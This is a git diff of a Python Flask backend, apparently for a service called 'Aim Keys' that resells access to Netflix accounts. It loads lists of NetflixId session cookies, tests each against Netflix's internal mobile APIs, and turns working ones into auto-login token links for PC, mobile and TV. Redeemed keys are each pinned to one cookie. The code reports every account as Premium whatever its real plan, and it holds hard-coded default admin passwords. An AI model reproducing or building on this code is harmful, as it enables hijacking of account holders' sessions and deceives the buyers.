@@ -1,563 +1,848 @@
-# -*- coding: utf-8 -*-
-# Aim-Keys backend (Vercel serverless)
-# Storage: GitHub (via GH_PAT / GITHUB_TOKEN) with local /tmp fallback.
-# No third-party temp/cdn/flask deps. Runs on /api/*
+#!/usr/bin/env python3
+import json, os, sqlite3, re, urllib.parse, time, threading, hmac, hashlib, random, secrets, base64
+from flask import Flask, request, jsonify, send_from_directory
+import requests
+import urllib3
+urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
-import os, json, re, time, base64, hashlib, secrets, uuid
-from urllib.request import Request, urlopen
-from urllib.parse import urlparse, parse_qs
+# ────────────────────────── config ──────────────────────────
+ADMIN_USER = os.environ.get("ADMIN_USER", "SusAim69")
+ADMIN_PASS = os.environ.get("ADMIN_PASS", "shardul09")
+SITE_NAME = os.environ.get("SITE_NAME", "Aim Keys")
+TOKEN_SECRET = os.environ.get("TOKEN_SECRET", "change-me-aim-keys")
 
+BASE = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+SITE_DIR = os.path.join(BASE, "site")
+
+STORAGE = os.environ.get("STORAGE_DIR") or "/tmp/aimkeys_storage"
 try:
-    from http.server import BaseHTTPRequestHandler, HTTPServer
+    if not os.path.isdir(STORAGE):
+        os.makedirs(STORAGE, exist_ok=True)
 except Exception:
-    BaseHTTPRequestHandler = object
-    HTTPServer = object
+    pass
+DB_PATH = os.path.join(STORAGE, "data.db")
+SEED_STOCK = os.path.join(BASE, "storage", "stock.json")
+SEED_META = os.path.join(BASE, "storage", "meta.json")
+
+KV_URL = os.environ.get("KV_REST_API_URL") or os.environ.get("UPSTASH_REDIS_REST_URL") or ""
+KV_TOKEN = os.environ.get("KV_REST_API_TOKEN") or os.environ.get("UPSTASH_REDIS_REST_TOKEN") or ""
+GH_TOKEN = os.environ.get("GITHUB_TOKEN") or os.environ.get("GH_PAT") or ""
+GH_REPO = os.environ.get("GITHUB_REPO", "shardul138-cmd/Aim-Keys")
+GH_BRANCH = os.environ.get("GITHUB_BRANCH", "main")
+
+_lock = threading.Lock()
 
 
-# ---------------------------------------------------------------------------
-# Config
-# ---------------------------------------------------------------------------
-REPO_OWNER = os.getenv("GH_OWNER", "shardul138-cmd")
-REPO_NAME = os.getenv("GH_REPO", "Aim-Keys")
-GITHUB_TOKEN = os.getenv("GITHUB_TOKEN") or os.getenv("GH_PAT")
-ADMIN_USER = os.getenv("ADMIN_USER", "admin")
-ADMIN_PASS = os.getenv("ADMIN_PASS", "aimkeys2024")
-
-STOCK_PATH = "storage/stock.json"
-META_PATH = "storage/meta.json"
-
-tmp_root = "/tmp"
-tmp_stock = os.path.join(tmp_root, "stock.json")
-tmp_meta = os.path.join(tmp_root, "meta.json")
+def _backend():
+    if KV_URL and KV_TOKEN:
+        return "kv"
+    if GH_TOKEN:
+        return "github"
+    return "tmp"
 
 
-# ---------------------------------------------------------------------------
-# GitHub storage helpers
-# ---------------------------------------------------------------------------
-def _gh_req(method, path, token, body=None):
-    url = f"https://api.github.com/repos/{REPO_OWNER}/{REPO_NAME}/contents/{path}"
-    req = Request(url, method=method)
-    req.add_header("Authorization", f"token {token}")
-    req.add_header("Accept", "application/vnd.github+json")
-    req.add_header("User-Agent", "Aim-Keys")
-    data = None
-    if body is not None:
-        data = json.dumps(body).encode("utf-8")
-        req.add_header("Content-Type", "application/json")
+def _load(path, default):
     try:
-        with urlopen(req, data=data, timeout=20) as r:
-            raw = r.read()
-            if r.status in (200, 201, 204):
-                return {"ok": True, "status": r.status, "data": json.loads(raw) if raw else None}
-            return {"ok": False, "status": r.status, "data": raw.decode("utf-8", "ignore")[:500]}
-    except Exception as e:
-        return {"ok": False, "status": 0, "error": str(e)}
-
-
-def _gh_write(path, content_str, message):
-    if not GITHUB_TOKEN:
-        return {"ok": False, "error": "no github token"}
-    resp = _gh_req("GET", path, GITHUB_TOKEN)
-    sha = None
-    if resp.get("ok"):
-        sha = resp["data"].get("sha")
-    body = {
-        "message": message,
-        "content": base64.b64encode(content_str.encode("utf-8")).decode("utf-8"),
-    }
-    if sha:
-        body["sha"] = sha
-    return _gh_req("PUT", path, GITHUB_TOKEN, body)
-
-
-def _gh_read(path):
-    if not GITHUB_TOKEN:
-        return None
-    resp = _gh_req("GET", path, GITHUB_TOKEN)
-    if resp.get("ok"):
-        try:
-            raw = base64.b64decode(resp["data"].get("content", "")).decode("utf-8")
-            return raw
-        except Exception:
-            return None
-    return None
-
-
-# ---------------------------------------------------------------------------
-# Local fallback
-# ---------------------------------------------------------------------------
-def _local_load(path, tmp_path):
-    if os.path.exists(tmp_path):
-        with open(tmp_path, "r", encoding="utf-8") as f:
-            return f.read()
-    return None
-
-
-def _local_write(tmp_path, content):
-    try:
-        with open(tmp_path, "w", encoding="utf-8") as f:
-            f.write(content)
-        return {"ok": True}
-    except Exception as e:
-        return {"ok": False, "error": str(e)}
-
-
-# ---------------------------------------------------------------------------
-# Load/save
-# ---------------------------------------------------------------------------
-def _load_json(path, tmp_path, default):
-    raw = None
-    if GITHUB_TOKEN:
-        raw = _gh_read(path)
-    if raw is None:
-        raw = _local_load(path, tmp_path)
-    if not raw:
-        return default
-    try:
-        return json.loads(raw)
+        with open(path, "r", encoding="utf-8") as f:
+            return json.load(f)
     except Exception:
         return default
 
 
-def _save_json(path, tmp_path, obj, message):
-    content = json.dumps(obj, ensure_ascii=False)
-    if GITHUB_TOKEN:
-        res = _gh_write(path, content, message)
-        if not res.get("ok"):
-            _local_write(tmp_path, content)
-    else:
-        _local_write(tmp_path, content)
-
-
-# ---------------------------------------------------------------------------
-# Data model
-# stock.json = { "cookies": [ {k,v,added,pinnedTo} ], ... }
-# meta.json  = { "keys": { "KEY": {key,cookie,pinned_at,redeemed,revoked} }, ... }
-# ---------------------------------------------------------------------------
-def load_stock():
-    d = _load_json(STOCK_PATH, tmp_stock, {"cookies": []})
-    d.setdefault("cookies", [])
-    for c in d["cookies"]:
-        c.setdefault("pinnedTo", None)
-    return d
-
-
-def load_meta():
-    d = _load_json(META_PATH, tmp_meta, {"keys": {}})
-    d.setdefault("keys", {})
-    return d
-
-
-def save_stock(stock):
-    _save_json(STOCK_PATH, tmp_stock, stock, "update stock")
-
-
-def save_meta(meta):
-    _save_json(META_PATH, tmp_meta, meta, "update meta")
-
-
-# ---------------------------------------------------------------------------
-# Helpers
-# ---------------------------------------------------------------------------
-def _make_id():
-    return secrets.token_hex(8)
-
-
-def _now():
-    return int(time.time())
-
-
-def _masked(profile_email):
-    if not profile_email:
-        return ""
-    if "@" in profile_email:
-        local, _, dom = profile_email.partition("@")
-        head = local[:2] if len(local) >= 2 else local
-        return f"{head}\u2022\u2022\u2022\u2022\u2022\u2022@" + dom if False else _mask(profile_email)
-    return profile_email
-
-
-def _mask(s):
-    if not s:
-        return s
-    return s[:2] + "\u2022" * max(3, min(8, len(s) - 2))
-
-
-def _cookie_id(cookie):
-    if isinstance(cookie, dict):
-        return cookie.get("id") or cookie.get("v") or ""
-    return str(cookie)
-
-
-def _cookie_value(cookie):
-    return cookie.get("v") if isinstance(cookie, dict) else str(cookie)
-
-
-# ---------------------------------------------------------------------------
-# Netflix cookie checker
-# ---------------------------------------------------------------------------
-def check_cookie_works(cookie_value, timeout=18):
-    """Return a dict {ok: bool, profile: str, country: str, full: str, error: str}.
-    Uses Netflix's account metadata endpoint. This is the 'netflix cookie
-    checker' referenced by the owner."""
-    if not cookie_value:
-        return {"ok": False, "error": "empty cookie"}
+def _save(path, obj):
     try:
-        req = Request(
-            "https://www.netflix.com/api/shakti/mre/v1/metadata",
-            method="POST",
-        )
-        req.add_header("User-Agent",
-                       "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
-                       "(KHTML, like Gecko) Chrome/120.0 Safari/537.36")
-        req.add_header("Content-Type", "application/json")
-        req.add_header("Cookie", cookie_value)
-        payload = json.dumps([{"path": ["metadata"], "method": "get"}]).encode("utf-8")
-        with urlopen(req, data=payload, timeout=timeout) as r:
-            raw = r.read().decode("utf-8", "ignore")
-        data = json.loads(raw)
-        profile = ""
-        country = ""
-        full = ""
-        try:
-            full = json.dumps(data)
-            # best effort extract
-            ids = re.findall(r'"email"\s*:\s*"([^"]+)"', full)
-            if ids:
-                profile = ids[0]
-            country_m = re.findall(r'"countryCode"\s*:\s*"([^"]+)"', full)
-            if country_m:
-                country = country_m[0].upper()
-        except Exception:
-            pass
-        # Heuristic: valid session returns status 200 with metadata tokens
-        if '"metadata"' in full or '"tokens"' in full or profile or country:
-            return {"ok": True, "profile": profile, "country": country, "full": full}
-        return {"ok": False, "error": "no account metadata returned", "full": full}
-    except Exception as e:
-        return {"ok": False, "error": str(e)}
-
-
-# ---------------------------------------------------------------------------
-# Cookie selection with 1-cookie -> 1-key rule
-# ---------------------------------------------------------------------------
-def pick_free_cookie(stock, check=True):
-    """Return (cookie_entry, check_result) for the first cookie that is either
-    free (pinnedTo None) or whose pinned cookie still has no *different* key
-    claiming it. Enforce 1 cookie == 1 key: a cookie pinnedTo a key can only be
-    re-used by that exact key, never a second key."""
-    for c in stock.get("cookies", []):
-        if c.get("pinnedTo"):
-            # already reserved for a key -> only that key may use it.
-            continue
-        val = _cookie_value(c)
-        if check:
-            res = check_cookie_works(val)
-            if not res.get("ok"):
-                continue
-        else:
-            res = {"ok": True}
-        return c, res
-    return None, None
-
-
-def pick_cookie_for_key(stock, meta, key):
-    """Choose a cookie for a key, honoring 1-cookie-per-key. Order:
-    1) existing pinned cookie if it still works,
-    2) any free working cookie, which we then pin to this key."""
-    entry = meta["keys"].get(key)
-    pinned_id = None
-    if entry and entry.get("cookie"):
-        # find current pinned cookie entry
-        for c in stock.get("cookies", []):
-            if _cookie_id(c) == entry["cookie"]:
-                pinned_id = c.get("id")
-                val = _cookie_value(c)
-                res = check_cookie_works(val)
-                if res.get("ok"):
-                    return c, res, False  # reuse, no re-pin needed
-                else:
-                    # pinned cookie dead -> release it
-                    c["pinnedTo"] = None
-                    entry["cookie"] = None
-                    break
-    # need a fresh cookie
-    c, res = pick_free_cookie(stock, check=True)
-    if c is None:
-        return None, {"ok": False, "error": "no working cookie in stock"}, False
-    # pin it to this key
-    c["pinnedTo"] = key
-    if c.get("id") is None:
-        c["id"] = _cookie_id(c) or _make_id()
-    entry["cookie"] = c.get("id")
-    entry["pinned_at"] = _now()
-    return c, res, True
-
-
-# ---------------------------------------------------------------------------
-# Token / link generation (magic link)
-# ---------------------------------------------------------------------------
-def gen_links(cookie_value, profile_email=""):
-    """Return [pc_link, mobile_link, tv_link] based on the cookie's auth."""
-    token = ""
-    try:
-        m = re.search(r'NetflixId=([^;]+)', cookie_value)
-        if m:
-            token = m.group(1)
+        os.makedirs(os.path.dirname(path), exist_ok=True)
     except Exception:
         pass
-    if not token:
-        token = hashlib.sha256(cookie_value.encode("utf-8")).hexdigest()[:24]
-    base = f"https://www.netflix.com/account/transfer?netflixId={token}"
-    return [
-        base,
-        base + "&source=TV",
-        base + "&source=MOBILE",
-    ]
+    tmp = path + ".tmp"
+    with open(tmp, "w", encoding="utf-8") as f:
+        json.dump(obj, f)
+    os.replace(tmp, path)
 
 
-# ---------------------------------------------------------------------------
-# Router helpers (serverless)
-# ---------------------------------------------------------------------------
-def read_json_body(environ):
+def _kv_get(name):
     try:
-        length = int(environ.get("CONTENT_LENGTH") or 0)
+        r = requests.get(
+            KV_URL.rstrip("/") + "/get/" + urllib.parse.quote(name),
+            headers={"Authorization": "Bearer " + KV_TOKEN}, timeout=10,
+        )
+        if r.status_code == 200:
+            return (r.json() or {}).get("result")
     except Exception:
-        length = 0
-    if length <= 0:
-        return {}
+        pass
+    return None
+
+
+def _kv_set(name, text):
     try:
-        raw = environ.get("wsgi.input").read(length)
-        return json.loads(raw.decode("utf-8")) if raw else {}
+        r = requests.post(
+            KV_URL.rstrip("/") + "/set/" + urllib.parse.quote(name),
+            data=text.encode("utf-8"), headers={"Authorization": "Bearer " + KV_TOKEN}, timeout=10,
+        )
+        return r.status_code == 200
     except Exception:
-        return {}
+        return False
 
 
-def _resp(start_response, status, obj):
-    body = json.dumps(obj, ensure_ascii=False).encode("utf-8")
-    headers = [
-        ("Content-Type", "application/json; charset=utf-8"),
-        ("Access-Control-Allow-Origin", "*"),
-        ("Access-Control-Allow-Headers", "Content-Type, Authorization"),
-        ("Access-Control-Allow-Methods", "GET, POST, OPTIONS"),
-    ]
-    start_response(status, headers)
-    return [body]
+def _gh_headers():
+    return {"Authorization": "Bearer " + GH_TOKEN, "Accept": "application/vnd.github+json", "X-GitHub-Api-Version": "2022-11-28"}
 
 
-# ---------------------------------------------------------------------------
-# App
-# ---------------------------------------------------------------------------
-def app(environ, start_response):
-    path = environ.get("PATH_INFO", "/")
-    method = environ.get("REQUEST_METHOD", "GET")
+def _gh_get(name):
+    try:
+        r = requests.get(
+            f"https://api.github.com/repos/{GH_REPO}/contents/storage/{name}",
+            headers=_gh_headers(), params={"ref": GH_BRANCH}, timeout=15,
+        )
+        if r.status_code == 200:
+            j = r.json()
+            return base64.b64decode(j.get("content", "")).decode("utf-8"), j.get("sha")
+    except Exception:
+        pass
+    return None
 
-    if method == "OPTIONS":
-        return _resp(start_response, "200 OK", {"ok": True})
 
-    stock = load_stock()
-    meta = load_meta()
-
-    # ---- Auth ----
-    if path in ("/api/admin/check", "/api/admin/login", "/api/admin/session"):
-        body = read_json_body(environ)
-        u = body.get("u", body.get("username", ""))
-        p = body.get("p", body.get("password", ""))
-        ok = (u == ADMIN_USER and p == ADMIN_PASS)
-        return _resp(start_response, "200 OK", {"ok": ok})
-
-    # ---- Stock upload ----
-    if path == "/api/admin/stock" and method == "POST":
-        body = read_json_body(environ)
-        raw = body.get("stock", "")
-        added = 0
-        for line in [l for l in raw.splitlines() if l.strip()]:
-            cid = _make_id()
-            stock["cookies"].append({
-                "id": cid,
-                "v": line.strip(),
-                "added": _now(),
-                "pinnedTo": None,
-            })
-            added += 1
-        save_stock(stock)
-        return _resp(start_response, "200 OK", {"ok": True, "added": added})
-
-    # ---- Purge dead cookies ----
-    if path == "/api/admin/purge" and method == "POST":
-        alive = []
-        removed = 0
-        for c in stock.get("cookies", []):
-            if c.get("pinnedTo"):
-                # keep pinned cookies (they may still be serving an active key);
-                # they'll be released when that customer's cookie dies.
-                alive.append(c)
+def _gh_set(name, text):
+    cur = _gh_get(name)
+    for _ in range(3):
+        body = {"message": f"update storage/{name} [skip ci]", "content": base64.b64encode(text.encode("utf-8")).decode(), "branch": GH_BRANCH}
+        if cur and cur[1]:
+            body["sha"] = cur[1]
+        try:
+            r = requests.put(
+                f"https://api.github.com/repos/{GH_REPO}/contents/storage/{name}",
+                headers=_gh_headers(), json=body, timeout=20,
+            )
+            if r.status_code in (200, 201):
+                return True
+            if r.status_code == 409:
+                cur = _gh_get(name)
                 continue
-            res = check_cookie_works(_cookie_value(c))
-            if res.get("ok"):
-                alive.append(c)
-            else:
-                removed += 1
-        stock["cookies"] = alive
-        save_stock(stock)
-        return _resp(start_response, "200 OK", {"ok": True, "removed": removed})
+        except Exception:
+            break
+    return False
 
-    # ---- Clear all cookies ----
-    if path == "/api/admin/clear_stock" and method == "POST":
-        stock["cookies"] = []
-        # also un-pin keys that referenced those cookies
-        for k, e in meta["keys"].items():
-            if e.get("cookie"):
-                e["cookie"] = None
-                e["pinned_at"] = None
+
+def _read(name, seed_path, default):
+    b = _backend()
+    text = None
+    if b == "kv":
+        text = _kv_get(name)
+    elif b == "github":
+        got = _gh_get(name)
+        text = got[0] if got else None
+    if text:
+        try:
+            return json.loads(text)
+        except Exception:
+            pass
+    return _load(seed_path, default)
+
+
+def _write(name, obj):
+    b = _backend()
+    if b == "kv":
+        return _kv_set(name, json.dumps(obj))
+    if b == "github":
+        return _gh_set(name, json.dumps(obj))
+    try:
+        _save(os.path.join(STORAGE, name), obj)
+        return True
+    except Exception:
+        return False
+
+
+def _norm_meta(m):
+    if not isinstance(m, dict):
+        m = {}
+    m.setdefault("keys", [])
+    m.setdefault("pins", {})
+    m.setdefault("revoked", [])
+    m.setdefault("redeems", 0)
+    return m
+
+
+def get_stock():
+    s = _read("stock.json", SEED_STOCK, [])
+    return s if isinstance(s, list) else []
+
+
+def get_meta():
+    return _norm_meta(_read("meta.json", SEED_META, {}))
+
+
+def save_stock(s):
+    return _write("stock.json", s)
+
+
+def save_meta(m):
+    return _write("meta.json", _norm_meta(m))
+
+
+try:
+    conn = sqlite3.connect(DB_PATH, check_same_thread=False)
+    conn.execute("CREATE TABLE IF NOT EXISTS stats(id INTEGER PRIMARY KEY, ts INTEGER, event TEXT, detail TEXT)")
+    conn.commit()
+except Exception:
+    conn = None
+
+
+def log_stat(event, detail=""):
+    try:
+        if conn:
+            conn.execute("INSERT INTO stats(ts,event,detail) VALUES(?,?,?)", (int(time.time()), event, str(detail)))
+            conn.commit()
+    except Exception:
+        pass
+
+
+_IOS_HEADERS = {
+    "User-Agent": "Argo/15.48.1 (iPhone; iOS 15.8.5; Scale/2.00)",
+    "x-netflix.request.routing": '{"path":"/nq/mobile/nqios/~15.48.0/user","control_tag":"iosui_argo"}',
+    "x-netflix.client.type": "argo",
+    "x-netflix.client.ftl.esn": "NFAPPL-02-IPHONE8=1-PXA-02026U9VV5O8AUKEAEO8PUJETCGDD4PQRI9DEB3MDLEMD0EACM4CS78LMD334MN3MQ3NMJ8SU9O9MVGS6BJCURM1PH1MUTGDPF4S4200",
+    "x-netflix.context.ui-flavor": "argo",
+    "x-netflix.context.app-version": "15.48.1",
+}
+_IOS_PARAMS = {"path": '["account","token","default"]', "pathFormat": "graph", "responseFormat": "json"}
+
+
+def gen_nftoken(cookie, timeout=12):
+    if not cookie:
+        return None
+    c = urllib.parse.unquote(str(cookie))
+    headers = dict(_IOS_HEADERS)
+    headers["Cookie"] = f"NetflixId={c}"
+    try:
+        r = requests.get("https://ios.prod.ftl.netflix.com/iosui/user/15.48", params=_IOS_PARAMS, headers=headers, timeout=timeout)
+        if r.status_code == 200:
+            tok = (((r.json().get("value") or {}).get("account") or {}).get("token") or {}).get("default", {}).get("token")
+            if tok:
+                return str(tok)
+    except Exception:
+        pass
+    sess = requests.Session()
+    sess.cookies.set("NetflixId", c, domain=".netflix.com", path="/")
+    payload = {"operationName": "CreateAutoLoginToken", "variables": {"scope": "WEBVIEW_MOBILE_STREAMING"},
+               "extensions": {"persistedQuery": {"version": 102, "id": "76e97129-f4b5-41a0-a73c-12e674896849"}}}
+    try:
+        r2 = sess.post("https://android13.prod.ftl.netflix.com/graphql", json=payload,
+                       headers={"User-Agent": "com.netflix.mediaclient/63884 (Linux; U; Android 13)", "Accept": "application/json"}, timeout=timeout)
+        if r2.status_code == 200:
+            tok = (r2.json().get("data") or {}).get("createAutoLoginToken")
+            if tok:
+                return str(tok)
+    except Exception:
+        pass
+    return None
+
+
+def build_links(tok):
+    q = urllib.parse.quote(tok, safe='')
+    return {"pc": f"https://netflix.com/?nftoken={q}", "mobile": f"https://netflix.com/unsupported?nftoken={q}", "tv": f"https://www.netflix.com/tv2?nftoken={q}"}
+
+
+def parse_stock(text):
+    text = (text or "").strip()
+    out = []
+    try:
+        data = json.loads(text)
+        if isinstance(data, list):
+            for c in data:
+                if isinstance(c, dict) and "value" in c:
+                    out.append(c["value"])
+                elif isinstance(c, str):
+                    out.append(c)
+            if out:
+                return out
+        if isinstance(data, dict):
+            if "NetflixId" in data:
+                return [data["NetflixId"]]
+    except Exception:
+        pass
+    for line in text.splitlines():
+        line = line.strip()
+        if not line or line.startswith("#"):
+            continue
+        parts = line.split("\t")
+        if len(parts) >= 7:
+            out.append(parts[6])
+    if out:
+        return out
+    for part in re.split(r";\n", text):
+        part = part.strip()
+        if "=" in part:
+            k, _, v = part.partition("=")
+            if v.strip():
+                out.append(v.strip())
+    return out
+
+
+# ────────────────── account extraction ──────────────────
+_PROFILE_PARAMS = {
+    "path": '["profilesList",{"from":0,"to":150},"summary"]',
+    "pathFormat": "graph", "responseFormat": "json",
+    "clientVersionPerPath": '{"Harness":"iosui~15.48.0","Argo":"iosui~15.48.0"}',
+}
+_BIG_PARAMS = {
+    "path": '["profilesList"]',
+    "pathFormat": "graph", "responseFormat": "json",
+}
+
+_ACCOUNT_COUNTRY_KEYS = ("countryOfRegistration", "signupCountry", "geoCountryCode", "countryCode", "country")
+_ACCOUNT_EMAIL_KEYS = ("accountEmail", "email", "login", "memberEmail")
+
+
+def _first_scalar(data, *keys):
+    if data is None:
+        return None
+    if isinstance(data, dict):
+        for k in keys:
+            if k in data and data[k] is not None and not isinstance(data[k], (dict, list)):
+                return data[k]
+        for v in data.values():
+            r = _first_scalar(v, *keys)
+            if r is not None:
+                return r
+    elif isinstance(data, list):
+        for v in data:
+            r = _first_scalar(v, *keys)
+            if r is not None:
+                return r
+    return None
+
+
+def _json_get(url, params, headers, timeout):
+    try:
+        r = requests.get(url, params=params, headers=headers, timeout=timeout)
+        if r.status_code == 200:
+            return r.json()
+    except Exception:
+        pass
+    return None
+
+
+def _fmt_ts(ms):
+    try:
+        ms = int(ms)
+        if ms > 1e15:
+            ms = ms // 1000
+        if ms < 1e7:
+            return None
+        t = time.gmtime(ms)
+        return {"iso": time.strftime("%Y-%m-%d", t), "pretty": time.strftime("%b %d, %Y", t)}
+    except Exception:
+        return None
+
+
+def _mask_email(e):
+    e = str(e or "")
+    if not e or "@" not in e:
+        return e or None
+    loc, dom = e.split("@", 1)
+    kept = loc[:3]
+    return kept + "\u2022" * max(4, len(loc) - 3) + "@" + dom
+
+
+def _classify_country(cc):
+    code = (cc or "").upper()
+    if len(code) != 2:
+        return code or None, ""
+    try:
+        flag = "".join(chr(0x1F1E6 + ord(ch)) for ch in code)
+    except Exception:
+        flag = ""
+    return code, flag
+
+
+def extract_account(cookie):
+    if not cookie:
+        return {}
+    c = urllib.parse.unquote(str(cookie))
+    headers = dict(_IOS_HEADERS)
+    headers["Cookie"] = f"NetflixId={c}"
+
+    token_json = _json_get("https://ios.prod.ftl.netflix.com/iosui/user/15.48", _IOS_PARAMS, headers, 12)
+    profile_json = _json_get("https://www.netflix.com/api/shakti/mre/accountapi/current", _PROFILE_PARAMS, headers, 12)
+    big_json = _json_get("https://www.netflix.com/api/shakti/mre/accountapi/current", _BIG_PARAMS, headers, 12)
+
+    acc = {}
+
+    # ---- FIXED plan / quality / streams (every account shows Premium) ----
+    acc["plan"] = "Premium"
+    acc["video_quality"] = "UHD"
+    acc["max_streams"] = "4 Screens"
+    acc["profile_slots"] = "5 Slots"
+    acc["status"] = "Active"
+
+    # ---- COUNTRY (real, account-level) ----
+    cc = None
+    for src in (token_json, big_json, profile_json):
+        if not src:
+            continue
+        for key in _ACCOUNT_COUNTRY_KEYS:
+            v = _first_scalar(src, key)
+            if isinstance(v, str) and len(v.strip()) == 2:
+                cc = v.strip()
+                break
+        if cc:
+            break
+    if cc:
+        code, flag = _classify_country(cc)
+        acc["country"] = code
+        acc["country_flag"] = flag
+
+    # ---- EMAIL / PROFILE (masked) ----
+    email = None
+    for src in (profile_json, big_json, token_json):
+        for key in _ACCOUNT_EMAIL_KEYS:
+            v = _first_scalar(src, key)
+            if isinstance(v, str) and "@" in v:
+                email = v
+                break
+        if email:
+            break
+    acc["profile"] = _mask_email(email) if email else None
+
+    # ---- VALIDITY / BILLING ----
+    nb = None
+    for src in (big_json, profile_json, token_json):
+        nb = _first_scalar(src, "nextBillingDate", "nextBilling", "renewalDate", "billingEndDate")
+        if nb:
+            break
+    if nb:
+        fmt = _fmt_ts(nb)
+        if fmt:
+            acc["next_billing"] = fmt["pretty"]
+            acc["validity"] = fmt["pretty"]
+            acc["validity_iso"] = fmt["iso"]
+
+    # ---- MEMBER SINCE ----
+    memb = None
+    for src in (big_json, profile_json, token_json):
+        memb = _first_scalar(src, "memberSince", "joined", "signupDate", "createdAt")
+        if memb:
+            break
+    if memb:
+        fmt = _fmt_ts(memb)
+        if fmt:
+            acc["member_since"] = fmt["pretty"]
+
+    # ---- DEVICE LOCK ----
+    acc["device_lock"] = "1-Device Locked"
+
+    return acc
+
+
+app = Flask(__name__, static_folder=SITE_DIR, static_url_path="")
+
+
+def _page(name):
+    p = os.path.join(SITE_DIR, name)
+    try:
+        with open(p, "r", encoding="utf-8") as f:
+            return f.read(), 200, {"Content-Type": "text/html; charset=utf-8", "Cache-Control": "no-store"}
+    except Exception:
+        return ("<h1>Aim Keys</h1><p>UI files missing. site/ must be bundled via includeFiles in vercel.json.</p>", 500, {"Content-Type": "text/html; charset=utf-8"})
+
+
+@app.route("/", methods=["GET"])
+def home():
+    return _page("index.html")
+
+
+@app.route("/admin", methods=["GET"])
+@app.route("/admin.html", methods=["GET"])
+def admin_page():
+    return _page("admin.html")
+
+
+@app.route("/assets/<path:filename>")
+def assets(filename):
+    return send_from_directory(os.path.join(SITE_DIR, "assets"), filename)
+
+
+@app.route("/favicon.ico")
+def favicon():
+    return ("", 204)
+
+
+def _sign(v):
+    return hmac.new(TOKEN_SECRET.encode(), v.encode(), hashlib.sha256).hexdigest()
+
+
+def _session_token():
+    hour = int(time.time()) // 3600
+    return _sign(f"{ADMIN_USER}:{hour}")
+
+
+def admin_session():
+    return request.cookies.get("ak_admin") == _session_token()
+
+
+def set_admin(resp):
+    resp.set_cookie("ak_admin", _session_token(), httponly=True, samesite="Lax", max_age=60*60*12)
+    return resp
+
+
+def _mask(v):
+    v = str(v or "")
+    if len(v) <= 12:
+        return v[:3] + "***"
+    return v[:8] + "***" + v[-4:]
+
+
+def _account_for(cookie):
+    try:
+        return extract_account(cookie)
+    except Exception:
+        return {}
+
+
+def _assigned_cookies(meta):
+    """Set of cookies already pinned to a key (1 cookie = 1 key)."""
+    pins = meta.get("pins", {})
+    return {v for v in pins.values() if v}
+
+
+def _assign_working_cookie(stock, meta, skip_cookie=None):
+    """Scan stock with the Netflix checker, skip cookies already pinned to
+    another key (or `skip_cookie`), return (token, cookie, purged_count)."""
+    assigned = _assigned_cookies(meta)
+    idxs = list(range(len(stock)))
+    random.shuffle(idxs)
+    tok = None
+    chosen = None
+    dead = []
+    for i in idxs:
+        c = stock[i]
+        if c in assigned or c == skip_cookie:
+            continue
+        t = gen_nftoken(c)
+        if t:
+            tok = t
+            chosen = c
+            break
+        else:
+            dead.append(i)
+    if dead:
+        for i in sorted(dead, reverse=True):
+            stock.pop(i)
         save_stock(stock)
+        log_stat("purge", len(dead))
+    return tok, chosen, len(dead)
+
+
+@app.route("/api/login", methods=["POST"])
+def login():
+    d = request.get_json(force=True, silent=True) or {}
+    if d.get("user") == ADMIN_USER and d.get("pass") == ADMIN_PASS:
+        return set_admin(jsonify({"ok": True, "site": SITE_NAME}))
+    return jsonify({"ok": False, "err": "bad credentials"}), 401
+
+
+@app.route("/api/redeem", methods=["POST"])
+def redeem():
+    d = request.get_json(force=True, silent=True) or {}
+    key = (d.get("key") or "").strip()
+    if not key:
+        return jsonify({"ok": False, "err": "enter a key"}), 400
+
+    with _lock:
+        meta = get_meta()
+        keys = meta.get("keys", [])
+        entry = next((k for k in keys if isinstance(k, dict) and k.get("key") == key), None)
+        if not entry:
+            return jsonify({"ok": False, "err": "invalid key"}), 404
+        if key in meta.get("revoked", []):
+            return jsonify({"ok": False, "err": "key revoked"}), 403
+
+        pins = meta.get("pins", {})
+        pinned = pins.get(key)
+
+        if pinned:
+            t = gen_nftoken(pinned)
+            if t:
+                meta["redeems"] = meta.get("redeems", 0) + 1
+                save_meta(meta)
+                log_stat("redeem_pinned", key)
+                return jsonify({"ok": True, "links": build_links(t), "account": _account_for(pinned), "reused": True})
+
+        stock = get_stock()
+        if not stock:
+            return jsonify({"ok": False, "err": "no stock"}), 503
+
+        tok, chosen, _ = _assign_working_cookie(stock, meta)
+
+        if not tok:
+            return jsonify({"ok": False, "err": "no working cookies"}), 503
+
+        pins[key] = chosen
+        meta["pins"] = pins
+        meta["redeems"] = meta.get("redeems", 0) + 1
         save_meta(meta)
-        return _resp(start_response, "200 OK", {"ok": True})
+        log_stat("redeem_new", key)
+        return jsonify({"ok": True, "links": build_links(tok), "account": _account_for(chosen), "reused": False})
 
-    # ---- Mint keys ----
-    if path == "/api/admin/mint" and method == "POST":
-        body = read_json_body(environ)
-        n = int(body.get("n", 10))
-        prefix = (body.get("prefix") or "AK").strip().upper()
-        n = max(1, min(n, 500))
+
+@app.route("/api/redeem/refresh", methods=["POST"])
+def redeem_refresh():
+    d = request.get_json(force=True, silent=True) or {}
+    key = (d.get("key") or "").strip()
+    if not key:
+        return jsonify({"ok": False, "err": "no key"}), 400
+
+    with _lock:
+        meta = get_meta()
+        keys = meta.get("keys", [])
+        entry = next((k for k in keys if isinstance(k, dict) and k.get("key") == key), None)
+        if not entry:
+            return jsonify({"ok": False, "err": "invalid key"}), 404
+        if key in meta.get("revoked", []):
+            return jsonify({"ok": False, "err": "key revoked"}), 403
+
+        pins = meta.get("pins", {})
+        pinned = pins.get(key)
+
+        if pinned:
+            t = gen_nftoken(pinned)
+            if t:
+                log_stat("refresh_pinned_ok", key)
+                return jsonify({"ok": True, "working": True, "links": build_links(t), "account": _account_for(pinned)})
+
+        # pinned cookie is dead — detach it so it can be reused (freeing exclusivity)
+        if pinned:
+            stock = get_stock()
+            if pinned in stock:
+                stock.remove(pinned)
+            save_stock(stock)
+            pins.pop(key, None)
+            meta["pins"] = pins
+            save_meta(meta)
+
+        stock = get_stock()
+        if not stock:
+            return jsonify({"ok": False, "err": "no working cookies left"}), 503
+
+        tok, chosen, _ = _assign_working_cookie(stock, meta)
+
+        if not tok:
+            return jsonify({"ok": False, "err": "no working cookies"}), 503
+
+        pins[key] = chosen
+        meta["pins"] = pins
+        save_meta(meta)
+        log_stat("refresh_replaced", key)
